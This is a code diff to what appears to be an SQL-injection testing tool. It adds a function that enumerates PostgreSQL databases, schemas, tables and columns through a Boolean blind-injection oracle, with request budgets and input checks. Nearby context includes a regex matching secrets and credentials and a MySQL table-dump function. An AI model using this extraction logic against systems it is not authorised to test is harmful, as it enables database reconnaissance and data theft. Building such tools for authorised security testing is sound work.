@@ -21,6 +21,7 @@ MAX_UNION_COLUMNS = 20
 MAX_SELECTED_DUMP_COLUMNS = 100
 MAX_BOOLEAN_METADATA_REQUESTS = 1200
 MAX_BOOLEAN_EXPLORER_REQUESTS = 3600
+MAX_POSTGRESQL_CATALOG_REQUESTS = 7000
 MIN_TIME_DELTA_MS = 1500
 _MARKER = "SWARM_UNION_7F3A91"
 _SENSITIVE = re.compile(r"(?:pass(?:word)?|secret|token|csrf|session|auth|cookie|api[_-]?key|credential)", re.I)
@@ -2161,6 +2162,133 @@ def enumerate_boolean_current_database(
         "Boolean SQLi is confirmed, but no registered DBMS current-database expression passed repeatable Boolean verification."
     )
 
+
+
+def enumerate_postgresql_metadata(
+    url: str, parameter: str, request: Callable[[str], ScannerObservation], *,
+    operation: str, baseline: ScannerObservation,
+    boolean_true_suffix: str, boolean_false_suffix: str,
+    database_name: str = "", schema_name: str = "", table_name: str = "",
+    probe_callback: Callable[[dict], None] | None = None,
+    request_budget: int = MAX_POSTGRESQL_CATALOG_REQUESTS,
+) -> SqlMetadataResult:
+    """Enumerate bounded PostgreSQL catalogs through the verified Boolean oracle.
+
+    PostgreSQL catalogs are database-local. Database names can be listed from
+    pg_database, but schemas/tables/columns are available only for the database
+    to which the vulnerable application is currently connected.
+    """
+    from swarm.engines.sql.adapters.postgresql import POSTGRESQL_ADAPTER
+
+    if operation not in {"databases", "schemas", "tables", "columns"}:
+        raise ValueError("Unsupported PostgreSQL catalog operation.")
+    if (isinstance(request_budget, bool) or not isinstance(request_budget, int)
+            or not 8 <= request_budget <= MAX_POSTGRESQL_CATALOG_REQUESTS):
+        raise ValueError("PostgreSQL catalog request budget is outside the supported bound.")
+    for label, value in (("database", database_name), ("schema", schema_name), ("table", table_name)):
+        if not isinstance(value, str) or len(value.encode("utf-8")) > 63:
+            raise ValueError(f"Selected PostgreSQL {label} name is invalid.")
+        if any(ord(char) < 0x20 or ord(char) == 0x7f for char in value):
+            raise ValueError(f"Selected PostgreSQL {label} name contains a control character.")
+    if operation in {"schemas", "tables", "columns"} and not database_name:
+        raise ValueError("Select a PostgreSQL database before catalog enumeration.")
+    if operation in {"tables", "columns"} and not schema_name:
+        raise ValueError("Select a PostgreSQL schema before table enumeration.")
+    if operation == "columns" and not table_name:
+        raise ValueError("Select a PostgreSQL table before column enumeration.")
+
+    pairs = parse_qsl(urlsplit(url).query, keep_blank_values=True, max_num_fields=256)
+    selected = next((value for name, value in pairs if name == parameter), None)
+    if selected is None:
+        raise ValueError("Selected parameter is absent from URL.")
+    context = classify_parameter_context(parameter, selected)
+    requests_used = [0]
+
+    def bounded_request(candidate_url: str) -> ScannerObservation:
+        if requests_used[0] >= request_budget:
+            raise ValueError("PostgreSQL catalog request budget exhausted.")
+        requests_used[0] += 1
+        return request(candidate_url)
+
+    def report(value: str, repetition: int, observation: ScannerObservation,
+               oracle_class: str = "UNKNOWN_CLASS") -> None:
+        if probe_callback is None:
+            return
+        outcome, failure_reason, _has_error = _probe_characteristics(observation, value)
+        probe_callback({
+            "phase": "probe", "technique": "enumeration",
+            "repetition": repetition, "status": observation.status_code,
+            "duration_ms": observation.duration_ms,
+            "response_bytes": observation.response_bytes,
+            "outcome": outcome, "failure_reason": failure_reason[:240],
+            "oracle_class": oracle_class,
+        })
+
+    remaining = request_budget - requests_used[0]
+    if remaining < 8:
+        raise ValueError("PostgreSQL catalog request budget exhausted.")
+    predicate, scalar = _generic_boolean_scalar_extractor(
+        url, parameter, selected, context, bounded_request, report,
+        baseline, boolean_true_suffix, boolean_false_suffix,
+        request_budget=remaining,
+    )
+
+    def extract_repeatable(expression: str) -> str:
+        first = scalar(expression, 200, "LENGTH", "SUBSTRING")
+        second = scalar(expression, 200, "LENGTH", "SUBSTRING")
+        if first != second:
+            raise ValueError("PostgreSQL catalog result was not repeatable.")
+        return first
+
+    current_database = ""
+    if operation != "databases":
+        current_database_matches = predicate(
+            f"current_database() = {POSTGRESQL_ADAPTER.quote_literal(database_name)}"
+        )
+        if not current_database_matches:
+            raise ValueError(
+                "Selected database is not the application's current PostgreSQL database; "
+                "PostgreSQL cannot enumerate another database's schemas over this connection."
+            )
+        current_database = database_name
+
+    if operation == "databases":
+        raw = extract_repeatable(POSTGRESQL_ADAPTER.database_list_expression(10))
+        databases = POSTGRESQL_ADAPTER.decode_hex_list(raw, 10)
+        return SqlMetadataResult(
+            database_name="", schemas=databases, tables=(), columns=(),
+            extraction_mode="boolean-postgresql",
+            evidence=({"source": "pg_catalog.pg_database", "limit": 10,
+                       "oracle": "repeatable_boolean"},),
+        )
+    if operation == "schemas":
+        raw = extract_repeatable(POSTGRESQL_ADAPTER.schema_list_expression(20))
+        schemas = POSTGRESQL_ADAPTER.decode_hex_list(raw, 20)
+        return SqlMetadataResult(
+            database_name=current_database, schemas=schemas, tables=(), columns=(),
+            extraction_mode="boolean-postgresql",
+            evidence=({"source": "information_schema.schemata", "limit": 20,
+                       "oracle": "repeatable_boolean"},),
+        )
+    if operation == "tables":
+        raw = extract_repeatable(POSTGRESQL_ADAPTER.table_list_expression(schema_name, 25))
+        tables = POSTGRESQL_ADAPTER.decode_hex_list(raw, 25)
+        return SqlMetadataResult(
+            database_name=current_database, schemas=(), tables=tables, columns=(),
+            extraction_mode="boolean-postgresql",
+            evidence=({"source": "information_schema.tables", "schema": schema_name,
+                       "limit": 25, "oracle": "repeatable_boolean"},),
+        )
+    raw = extract_repeatable(
+        POSTGRESQL_ADAPTER.column_list_expression(schema_name, table_name, 30)
+    )
+    columns = POSTGRESQL_ADAPTER.decode_column_list(raw, 30)
+    return SqlMetadataResult(
+        database_name=current_database, schemas=(), tables=(), columns=columns,
+        extraction_mode="boolean-postgresql",
+        evidence=({"source": "information_schema.columns", "schema": schema_name,
+                   "table": table_name, "limit": 30, "oracle": "repeatable_boolean"},),
+    )
 
 def dump_mysql_table_data(
     url: str, parameter: str, request: Callable[[str], ScannerObservation], *,
